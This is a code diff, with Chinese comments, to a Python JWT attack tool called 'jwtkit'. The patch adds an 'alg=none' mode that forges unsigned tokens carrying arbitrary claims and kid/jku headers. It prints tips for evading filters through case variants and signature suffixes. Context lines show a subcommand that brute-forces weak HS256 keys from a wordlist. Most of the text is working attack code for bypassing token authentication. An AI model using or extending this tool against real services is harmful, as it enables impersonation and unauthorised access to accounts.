@@ -284,9 +284,27 @@ def cmd_jwks(secret: str, kid: str) -> int:
 
 
 def cmd_forge(claims: dict[str, str], header_extra: dict[str, str],
-              secret: str, jwks_file: str, kid: str, jku: str) -> int:
+              secret: str, jwks_file: str, kid: str, jku: str, alg: str = "") -> int:
+    # alg=none：服务端"只验结构不验签"或信任 header 里的 alg 时一发命中
+    want_none = alg.lower() == "none" or any(
+        str(v).lower() == "none" for k, v in (header_extra or {}).items() if k == "alg")
+    if want_none:
+        header: dict = {"alg": "none", "typ": "JWT"}
+        if kid:
+            header["kid"] = kid
+        if jku:
+            header["jku"] = jku
+        header.update({k: v for k, v in (header_extra or {}).items()})
+        header["alg"] = "none"
+        payload = {k: _maybe_json(v) for k, v in claims.items()}
+        tok = (b64u(json.dumps(header, separators=(",", ":")).encode()) + "." +
+               b64u(json.dumps(payload, separators=(",", ":")).encode()) + ".")
+        print(tok)
+        print("# alg=none；若被拒再试 'None'/'NONE' 大小写与空/任意签名后缀",
+              file=sys.stderr)
+        return 0
     if not secret and not jwks_file:
-        print("jwtkit: 需要 --secret 或 --jwks-file", file=sys.stderr)
+        print("jwtkit: 需要 --secret 或 --jwks-file（或 --alg none）", file=sys.stderr)
         return 1
     if jwks_file:
         data = json.loads(Path(jwks_file).read_text(encoding="utf-8"))
@@ -298,7 +316,7 @@ def cmd_forge(claims: dict[str, str], header_extra: dict[str, str],
             return 1
         secret = b64u_dec(match["k"]).decode()
         kid = kid or match.get("kid", "")
-    header: dict = {"alg": "HS256", "typ": "JWT"}
+    header: dict = {"alg": alg or "HS256", "typ": "JWT"}
     if kid:
         header["kid"] = kid
     if jku:
@@ -430,6 +448,7 @@ def main(argv: list[str] | None = None) -> int:
     p.add_argument("--header", default="", help="额外 header k=v,k=v")
     p.add_argument("--kid", default="")
     p.add_argument("--jku", default="")
+    p.add_argument("--alg", default="", help="HS256|none（none=空签名篡改）")
     p = sub.add_parser("crack", help="HS256 弱密钥爆破")
     p.add_argument("token")
     p.add_argument("--wordlist", required=True)
@@ -469,7 +488,7 @@ def main(argv: list[str] | None = None) -> int:
     if a.cmd == "forge":
         try:
             return cmd_forge(parse_kv(a.claims), parse_kv(a.header), a.secret,
-                             a.jwks_file, a.kid, a.jku)
+                             a.jwks_file, a.kid, a.jku, getattr(a, "alg", ""))
         except ValueError as e:
             print(f"jwtkit: {e}", file=sys.stderr)
             return 1
